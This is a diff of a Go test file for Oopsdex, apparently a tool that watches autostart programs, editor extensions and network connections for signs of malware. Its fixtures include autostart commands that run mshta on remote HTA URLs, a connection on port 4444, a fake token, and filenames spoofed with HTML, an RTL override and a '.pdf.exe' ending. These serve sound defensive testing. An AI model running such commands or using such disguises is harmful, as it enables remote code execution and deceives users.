@@ -24,6 +24,8 @@ type computer struct {
 	starts      []guard.Start
 	unread      []string
 	connections []guard.Connection
+	unseen      []string
+	extensions  []guard.Extension
 	startup     bool
 	broken      error // of the start with the computer
 	open        bool  // the window
@@ -55,16 +57,15 @@ func newComputer(t *testing.T) *computer {
 	}
 	folder := t.TempDir()
 	c := &computer{now: time.Date(2026, 3, 9, 14, 2, 0, 0, time.Local), known: filepath.Join(folder, "guard.json")}
+	c.extensions = []guard.Extension{{ID: "maker.colours", Version: "1.2", Editor: "VS Code"}, {ID: "maker.file", Version: "3", Editor: "Cursor", FromFile: true}}
 	c.watch = New(Options{
 		Computer: Computer{
 			Starts:      func() ([]guard.Start, []string) { return c.starts, c.unread },
-			Connections: func() ([]guard.Connection, []string) { return c.connections, nil },
-			Extensions: func() []guard.Extension {
-				return []guard.Extension{{ID: "maker.colours", Version: "1.2", Editor: "VS Code"}, {ID: "maker.file", Version: "3", Editor: "Cursor", FromFile: true}}
-			},
+			Connections: func() ([]guard.Connection, []string) { return c.connections, c.unseen },
+			Extensions:  func() []guard.Extension { return c.extensions },
 		},
 		Signs: signs, Checks: checks, Known: c.known, Startup: c, Program: "/opt/oopsdex",
-		Settings: settings.Open(filepath.Join(folder, "app.json")),
+		Settings: answered(filepath.Join(folder, "app.json")),
 		Notify: func(list ...notice.Notice) {
 			for _, n := range list {
 				c.notices = append(c.notices, n.Title)
@@ -76,6 +77,13 @@ func newComputer(t *testing.T) *computer {
 	})
 	c.watch.now = func() time.Time { return c.now }
 	return c
+}
+
+// answered are the settings after the first start.
+func answered(file string) *settings.Settings {
+	s := settings.Open(file)
+	s.Asked = true
+	return s
 }
 
 // first is the start of the app.
@@ -125,7 +133,7 @@ func TestFirstLook(t *testing.T) {
 	c.unread = []string{"/etc/crontab"}
 	c.first()
 	v := c.wantTitle(t, "Oopsdex is watching")
-	if v.Looked != "1 program that starts by itself and 2 editor extensions" {
+	if v.Looked != "1 program that starts by itself, 2 editor extensions and 0 open connections" {
 		t.Errorf("looked at %q", v.Looked) // Oopsdex itself doesn't count
 	}
 	if !strings.Contains(v.Text, "no sign of malware. That doesn't mean that there is none") {
@@ -174,12 +182,215 @@ func TestNewPrograms(t *testing.T) {
 	c.later()
 	c.wantNotices(t, "Editor has another command now")
 
-	c.starts = slices.Delete(c.starts, 2, 3) // somebody removed the loader
+	c.starts = slices.Delete(c.starts, 2, 3)
 	c.later()
-	c.wantTitle(t, "Oopsdex is watching")
+	v = c.wantTitle(t, "One program wanted to stay on your computer")
+	if says := v.Items[0].Says; says != "started by itself with the computer. It was there from 14:02 to 14:03, and isn't there any more" || !v.Items[0].Gone {
+		t.Errorf("got %q", says)
+	}
 	c.starts = append(c.starts, start("Loader", bad))
 	c.later()
 	c.wantTitle(t, "One program wants to stay on your computer")
+	c.wantNotices(t)
+	if err := c.watch.Hide(v.Items[0].ID); err == nil {
+		t.Error("it hides a program that still starts by itself")
+	}
+}
+
+// What was there for a short time only is the interesting part. It must not disappear without an answer.
+func TestGone(t *testing.T) {
+	c := newComputer(t)
+	c.starts = []guard.Start{start("Loader", bad)}
+	c.first()
+	c.wantNotices(t, "Look at Loader")
+	c.starts = nil
+	c.later()
+	for range 3 {
+		c.later()
+	}
+	v := c.wantTitle(t, "One program wanted to stay on your computer")
+	if strings.Contains(v.Text, "no sign") {
+		t.Errorf("got the text %q", v.Text)
+	}
+	if says := v.Items[0].Says; says != "started by itself with the computer. It was there until 14:02, and isn't there any more" {
+		t.Errorf("got %q", says)
+	}
+	if err := c.watch.Hide(v.Items[0].ID); err != nil {
+		t.Fatal(err)
+	}
+	c.wantTitle(t, "Oopsdex is watching")
+	c.starts = []guard.Start{start("Loader", bad)}
+	c.later()
+	c.wantNotices(t, "Look at Loader") // it is back
+	c.wantTitle(t, "One program wants to stay on your computer")
+
+	// Another command in the same place is the same program.
+	c.starts = []guard.Start{start("Loader", "mshta https://203.0.113.25/b.hta")}
+	c.later()
+	if v := c.wantTitle(t, "One program wants to stay on your computer"); !strings.Contains(v.Items[0].Command, "203.0.113.25") {
+		t.Errorf("got %+v", v.Items)
+	}
+}
+
+// The first start asks a question, but what somebody should look at is more important.
+func TestAskWithFinding(t *testing.T) {
+	c := newComputer(t)
+	c.watch.o.Settings.Asked = false
+	c.wantTitle(t, "Oopsdex is looking at your computer")
+	c.first()
+	if v := c.wantTitle(t, "Keep watching after a restart?"); v.Top != TopAsk || !v.Ask {
+		t.Errorf("got %q at the top", v.Top)
+	}
+	c.starts = []guard.Start{start("Loader", bad), start("Other", "mshta https://203.0.113.25/b.hta")}
+	c.later()
+	v := c.wantTitle(t, "Look at these 2 programs")
+	if v.Top != TopItem || !v.Ask || len(v.Items) != 2 || v.Items[0].Why == "" {
+		t.Errorf("the question hides it: %+v", v)
+	}
+}
+
+// Without a place for icons, the text doesn't promise one.
+func TestAskWithoutTray(t *testing.T) {
+	c := newComputer(t)
+	c.watch.o.Settings.Asked = false
+	c.first()
+	if v := c.watch.View(); !strings.Contains(v.Text, "near the clock") {
+		t.Errorf("got %q", v.Text)
+	}
+	c.watch.o.Tray = func() bool { return false }
+	if v := c.watch.View(); strings.Contains(v.Text, "clock") {
+		t.Errorf("got %q", v.Text)
+	}
+}
+
+// A sign from the handbook says more than an unusual folder, also if it is older.
+func TestSignsFirst(t *testing.T) {
+	c := newComputer(t)
+	c.starts = []guard.Start{start("Loader", bad)}
+	c.first()
+	c.starts = append(c.starts, start("Updater", "/home/sara/Downloads/updater"))
+	c.later()
+	if v := c.wantTitle(t, "Look at these 2 programs"); v.Items[0].Name != "Loader" {
+		t.Errorf("%s comes first", v.Items[0].Name)
+	}
+}
+
+// If a look never ends, the page must not say that Oopsdex is watching.
+func TestLookHangs(t *testing.T) {
+	c := newComputer(t)
+	c.first()
+	for range maxBeats - 1 {
+		c.watch.beat()
+	}
+	c.wantTitle(t, "Oopsdex is watching")
+	c.watch.beat()
+	c.watch.beat()
+	c.wantNotices(t, "Oopsdex can't look at your computer")
+	if v := c.wantTitle(t, "Oopsdex can't look at your computer right now"); !strings.HasPrefix(v.Text, "Its last look was at 14:02.") {
+		t.Errorf("got %q", v.Text)
+	}
+	c.later() // it answers again
+	c.wantTitle(t, "Oopsdex is watching")
+
+	c.starts = []guard.Start{start("Loader", bad)}
+	c.later()
+	c.notices = nil
+	for range maxBeats {
+		c.watch.beat()
+	}
+	if v := c.wantTitle(t, "One program wants to stay on your computer"); !strings.Contains(v.Note, "can't look") {
+		t.Errorf("got the note %q", v.Note)
+	}
+	c.later()
+	c.watch.Stop(time.Hour)
+	for range maxBeats {
+		c.watch.beat()
+	}
+	if v := c.watch.View(); v.Note != "Paused until 15:03" {
+		t.Errorf("got the note %q", v.Note)
+	}
+}
+
+// The page answers also while a look waits for a file.
+func TestPageDoesNotWait(t *testing.T) {
+	c := newComputer(t)
+	c.first()
+	c.watch.work.Lock() // a look reads a file on a disk that doesn't answer
+	defer c.watch.work.Unlock()
+	done := make(chan bool)
+	go func() {
+		c.watch.View()
+		c.watch.beat()
+		c.watch.Stop(time.Hour)
+		done <- true
+	}()
+	select {
+	case <-done:
+	case <-time.After(10 * time.Second):
+		t.Fatal("it waits")
+	}
+}
+
+func TestExtensions(t *testing.T) {
+	c := newComputer(t)
+	c.first()
+	c.wantNotices(t)
+	c.extensions = append(c.extensions, guard.Extension{ID: "other.theme", Version: "1", Editor: "VS Code", FromFile: true}, guard.Extension{ID: "maker.go", Version: "2", Editor: "VS Code"})
+	c.later()
+	c.wantNotices(t, "other.theme is new in VS Code")
+	v := c.watch.View()
+	if len(v.News) != 1 || v.News[0].Name != "other.theme" || v.News[0].Says != "is an extension of VS Code that came from a file" || len(v.Extensions) != 2 {
+		t.Errorf("got %+v and %+v", v.News, v.Extensions)
+	}
+	if err := c.watch.KnowExtensions(); err != nil {
+		t.Fatal(err)
+	}
+	v = c.watch.View()
+	if len(v.Extensions) > 0 || len(v.Known) != 2 || v.Known[0].Name != "maker.file 3" || v.Known[0].Note != "Extension of Cursor" {
+		t.Errorf("got %+v and %+v", v.Extensions, v.Known)
+	}
+	c.later()
+	c.wantNotices(t)
+	if err := c.watch.TakeBack(v.Known[0].ID); err != nil {
+		t.Fatal(err)
+	}
+	if v := c.watch.View(); len(v.Extensions) != 1 || len(v.Known) != 1 {
+		t.Errorf("got %+v and %+v", v.Extensions, v.Known)
+	}
+}
+
+// "No program is online" would be wrong when Oopsdex can't see it.
+func TestUnseen(t *testing.T) {
+	c := newComputer(t)
+	c.first()
+	if v := c.watch.View(); v.NoProgram != "No program has an open connection." || v.Hidden != "" {
+		t.Errorf("got %q and %q", v.NoProgram, v.Hidden)
+	}
+	c.unseen = []string{guard.Behind + "203.0.113.24:443", guard.Behind + "203.0.113.25:443"}
+	c.watch.tick(1)
+	v := c.watch.View()
+	if want := "Your computer talks to 2 addresses, but Oopsdex can't see which programs do that."; v.NoProgram != "" || v.Hidden != want || !strings.HasSuffix(v.Text, want) {
+		t.Errorf("got %q, %q and %q", v.NoProgram, v.Hidden, v.Text)
+	}
+	if !strings.HasSuffix(v.Looked, " and 2 open connections") {
+		t.Errorf("got %q", v.Looked)
+	}
+	c.unseen = c.unseen[:1]
+	c.connections = []guard.Connection{talks("/opt/chat", "203.0.113.24:443")}
+	c.watch.tick(1)
+	if v := c.watch.View(); v.Hidden != "Your computer also talks to 1 address, but Oopsdex can't see which program does that." || v.NoProgram != "" {
+		t.Errorf("got %q", v.Hidden)
+	}
+	c.unseen = nil
+	c.watch.tick(1)
+	if v := c.watch.View(); v.Hidden != "" || v.NoProgram != "" {
+		t.Errorf("got %q and %q", v.NoProgram, v.Hidden)
+	}
+	c.unseen, c.connections = []string{"the programs of other users"}, nil // macOS
+	c.watch.tick(1)
+	if v := c.watch.View(); !strings.HasPrefix(v.NoProgram, "Oopsdex sees no program") {
+		t.Errorf("got %q", v.NoProgram)
+	}
 }
 
 // If the system can't answer for a place, nobody removed what is there.
@@ -202,7 +413,7 @@ func TestConnections(t *testing.T) {
 	c.watch.tick(1)
 	c.wantNotices(t, "run is online")
 	v := c.wantTitle(t, "One program in an unusual place is online")
-	if says := v.Items[0].Says; says != "talked to 203.0.113.24:4444 at 14:02" {
+	if says := v.Items[0].Says; says != "talked to 203.0.113.24 (port 4444) at 14:02" {
 		t.Errorf("got %q", says)
 	}
 	var names []string
@@ -234,7 +445,7 @@ func TestKnow(t *testing.T) {
 	v := c.wantTitle(t, "Look at these 2 programs") // that one starts by itself and is online is one thing
 	at := slices.IndexFunc(v.Items, func(i Item) bool { return i.Name == "Run" })
 	id := v.Items[at].ID
-	if also := v.Items[at].Also; !slices.Equal(also, []string{"It also talked to 203.0.113.24:443 at 14:02."}) {
+	if also := v.Items[at].Also; !slices.Equal(also, []string{"It also talked to 203.0.113.24 at 14:02."}) {
 		t.Errorf("got %q", also)
 	}
 	if v.Programs[0].Item != id {
@@ -246,12 +457,17 @@ func TestKnow(t *testing.T) {
 	if err := c.watch.Know(id); err != nil {
 		t.Fatal(err)
 	}
-	v = c.wantTitle(t, "One program wants to stay on your computer") // the start of the same file is known, too
-	if v.Items[0].Name != "Loader" {
+	v = c.wantTitle(t, "Oopsdex won't show Run again")
+	if len(v.Items) != 1 || v.Items[0].Name != "Loader" { // the start of the same file is known, too
 		t.Errorf("got %+v", v.Items)
 	}
+	c.watch.Next()
+	c.wantTitle(t, "One program wants to stay on your computer")
 	if err := c.watch.Know(id); err == nil {
 		t.Error("no error for something that isn't there any more")
+	}
+	if len(v.Known) != 2 || v.Known[0].Name != "run" && v.Known[0].Name != "Run" {
+		t.Errorf("got the list %+v", v.Known)
 	}
 
 	again := newComputer(t)
@@ -288,6 +504,73 @@ func TestKnowOneCommand(t *testing.T) {
 	if err := c.watch.Know(v.Items[0].ID); err != nil {
 		t.Fatal(err)
 	}
+	c.watch.Next()
+	c.wantTitle(t, "One program wants to stay on your computer")
+}
+
+// One wrong click must not be final.
+func TestTakeBack(t *testing.T) {
+	c := newComputer(t)
+	c.starts = []guard.Start{start("Loader", bad), start("Other", "mshta https://203.0.113.25/b.hta")}
+	c.first()
+	c.notices = nil
+	before := c.watch.View()
+	if err := c.watch.Know(before.Items[0].ID); err != nil {
+		t.Fatal(err)
+	}
+	if v := c.watch.View(); v.Top != TopAnswer || len(v.Items) != 1 || len(v.Known) != 1 {
+		t.Errorf("got %+v", v)
+	}
+	if err := c.watch.Undo(); err != nil {
+		t.Fatal(err)
+	}
+	if v := c.watch.View(); v.Top != TopItem || len(v.Items) != 2 || v.Items[0].ID != before.Items[0].ID || len(v.Known) > 0 {
+		t.Errorf("after undo: %+v", v)
+	}
+	if err := c.watch.Undo(); err == nil {
+		t.Error("a second undo gives no error")
+	}
+
+	// Later, in the list of what somebody knows.
+	c.watch.Know(before.Items[0].ID)
+	c.watch.Next()
+	known := c.watch.View().Known
+	if err := c.watch.TakeBack(known[0].ID); err != nil {
+		t.Fatal(err)
+	}
+	c.later()
+	v := c.wantTitle(t, "Look at these 2 programs")
+	if len(v.Known) > 0 || strings.Contains(v.Items[0].Says, "new") || v.Items[0].When != "" {
+		t.Errorf("got %+v and %+v", v.Known, v.Items[0]) // it isn't new
+	}
+	c.wantNotices(t) // they are looking at it
+	if err := c.watch.TakeBack(known[0].ID); err == nil && len(c.watch.View().Items) != 2 {
+		t.Error("it takes something else back")
+	}
+	if err := c.watch.TakeBack(99); err == nil {
+		t.Error("no error for something that isn't in the list")
+	}
+
+	// Something new is more important than the text about the last answer.
+	c.watch.Know(v.Items[0].ID)
+	c.starts = append(c.starts, start("Third", "mshta https://203.0.113.26/c.hta"))
+	c.later()
+	c.wantTitle(t, "Look at these 2 programs")
+}
+
+// If it can't save the answer, the item stays, with a sentence that everybody understands.
+func TestCannotSave(t *testing.T) {
+	c := newComputer(t)
+	c.starts = []guard.Start{start("Loader", bad)}
+	c.first()
+	if err := os.Mkdir(c.known+".part", 0o700); err != nil {
+		t.Fatal(err)
+	}
+	err := c.watch.Know(c.watch.View().Items[0].ID)
+	var problem *Problem
+	if !errors.As(err, &problem) || problem.Says != notSaved || problem.Detail == "" {
+		t.Errorf("got %+v", err)
+	}
 	c.wantTitle(t, "One program wants to stay on your computer")
 }
 
@@ -299,8 +582,8 @@ func TestBrokenKnown(t *testing.T) {
 	c.watch = New(c.watch.o)
 	c.starts = []guard.Start{start("Loader", bad)}
 	c.first()
-	if v := c.watch.View(); v.Problem == "" || len(v.Items) != 1 {
-		t.Errorf("got the problem %q and %d items", v.Problem, len(v.Items))
+	if v := c.watch.View(); v.Problem == nil || v.Problem.Detail == "" || len(v.Items) != 1 {
+		t.Errorf("got the problem %v and %d items", v.Problem, len(v.Items))
 	}
 }
 
@@ -309,7 +592,7 @@ func TestStop(t *testing.T) {
 	c.connections = []guard.Connection{talks("/opt/chat", "203.0.113.24:443")}
 	c.first()
 	c.watch.Stop(time.Hour)
-	v := c.wantTitle(t, "Oopsdex doesn't look until 15:02")
+	v := c.wantTitle(t, "Paused until 15:02")
 	if !v.Stopped || len(v.Programs) > 0 {
 		t.Errorf("got %+v", v)
 	}
@@ -331,13 +614,42 @@ func TestStop(t *testing.T) {
 
 	c.watch.Stop(24 * time.Hour)
 	c.watch.Know(1)
-	c.wantTitle(t, "Oopsdex doesn't look until 10 March, 15:03")
+	c.watch.Next()
+	c.wantTitle(t, "Paused until 10 March, 15:03")
 	c.watch.Start()
 	c.wantTitle(t, "Oopsdex is watching")
 }
 
+// A pause must not get longer when somebody sets the clock back.
+func TestStopAndClock(t *testing.T) {
+	c := newComputer(t)
+	c.first()
+	c.watch.Stop(time.Hour)
+	c.now = c.now.Add(10 * time.Minute)
+	if c.watch.watching() || !c.watch.Stopped() {
+		t.Error("the pause is over after 10 minutes")
+	}
+	c.now = c.now.Add(-7 * 24 * time.Hour)
+	c.watch.watching()
+	if c.watch.Stopped() {
+		t.Error("the pause lasts a week longer")
+	}
+
+	// Only 30 minutes back: the clock that nobody can change says when it is over.
+	now := time.Now()
+	c.watch.now = func() time.Time { return now }
+	c.watch.Stop(time.Hour)
+	c.watch.pausedAt = now.Add(-time.Hour)
+	c.watch.until = now.Round(0).Add(30 * time.Minute)
+	c.watch.watching()
+	if c.watch.Stopped() {
+		t.Error("the pause lasts more than an hour")
+	}
+}
+
 func TestStartWithComputer(t *testing.T) {
 	c := newComputer(t)
+	c.watch.o.Settings.Asked = false
 	c.first()
 	if v := c.watch.View(); !v.Ask || v.Startup {
 		t.Errorf("the first start doesn't ask: %+v", v)
@@ -408,7 +720,7 @@ func TestTextFromOutside(t *testing.T) {
 	c.first()
 	secret := "ghp_" + strings.Repeat("a1B2", 9)
 	c.starts = []guard.Start{
-		start("<img src=x>\u202etxt."+strings.Repeat("long", 50), "/tmp/x --token "+secret),
+		start("<img src=x>\u202etxt."+strings.Repeat("long", 50)+".pdf.exe", "/tmp/x --token "+secret),
 		start("Chat", "/opt/chat --token "+secret),
 	}
 	c.later()
@@ -422,7 +734,7 @@ func TestTextFromOutside(t *testing.T) {
 		}
 	}
 	name := []rune(c.watch.View().Items[0].Name)
-	if len(name) != maxName || !strings.HasPrefix(string(name), "<img src=x>?txt.") {
+	if len(name) != maxName || !strings.HasPrefix(string(name), "<img src=x>?txt.") || !strings.HasSuffix(string(name), "long.pdf.exe") {
 		t.Errorf("got the name %q", string(name)) // the page shows HTML as text
 	}
 	if strings.Contains(strings.Join(c.notices, " "), "/tmp/x") {
@@ -443,17 +755,52 @@ func TestNoNull(t *testing.T) {
 	}
 }
 
-func TestOnThisComputer(t *testing.T) {
-	file := filepath.Join(t.TempDir(), "x")
-	if err := os.WriteFile(file, nil, 0o600); err != nil {
-		t.Fatal(err)
-	}
-	for program, want := range map[string]bool{
-		file: true, filepath.Dir(file): false, file + "y": false, "x": false, "": false,
-		`\\203.0.113.24\share\x.exe`: false, "//203.0.113.24/share/x.exe": false, `\\?\UNC\203.0.113.24\x.exe`: false,
+// A name can have signs that nobody sees, so that it looks like another one.
+func TestInvisibleSigns(t *testing.T) {
+	w := newComputer(t).watch
+	for text, want := range map[string]string{
+		"Micro\u200bsoft": "Micro?soft", "a\u200db": "a?b", "\ufeffa": "?a", "a\u2028b": "a?b", "a\u2029b": "a?b", "a\u00adb": "a?b", "a\u3164b": "a?b",
+		"Zażółć 微信 ❤️": "Zażółć 微信 ❤️",
 	} {
-		if got := onThisComputer(program); got != want {
-			t.Errorf("%q: got %v", program, got)
+		if got := w.clean(text, maxName); got != want {
+			t.Errorf("%q: got %q", text, got)
 		}
+	}
+}
+
+// A command can have a MB. The page must not wait for it.
+func TestLongText(t *testing.T) {
+	c := newComputer(t)
+	secret := "ghp_" + strings.Repeat("a1B2", 9)
+	command := "mshta https://203.0.113.24/a.hta --token " + secret + strings.Repeat(" some more", 1e5) + " --token " + secret + " last"
+	c.starts = []guard.Start{start("Loader", command)}
+	c.first()
+	began := time.Now()
+	for range 10 {
+		c.watch.View()
+	}
+	if took := time.Since(began); took > 5*time.Second {
+		t.Errorf("10 views take %v", took)
+	}
+	got := c.watch.View().Items[0].Command
+	if n := len([]rune(got)); n != maxText || !strings.HasPrefix(got, "mshta https://203.0.113.24/a.hta --token") || !strings.HasSuffix(got, "last") || strings.Contains(got, "a1B2") {
+		t.Errorf("got %d letters: %.200s", n, got)
+	}
+
+	// A name that begins a private key hides only itself.
+	c.watch.clean("-----BEGIN PRIVATE KEY-----", maxName)
+	if got := c.watch.clean("Editor", maxName); got != "Editor" {
+		t.Errorf("got %q", got)
+	}
+}
+
+func TestZoom(t *testing.T) {
+	w := newComputer(t).watch
+	if got := w.Zoom(); got != 1 {
+		t.Errorf("got %v", got)
+	}
+	w.SetZoom(1.5)
+	if got := w.Zoom(); got != 1.5 {
+		t.Errorf("got %v", got)
 	}
 }
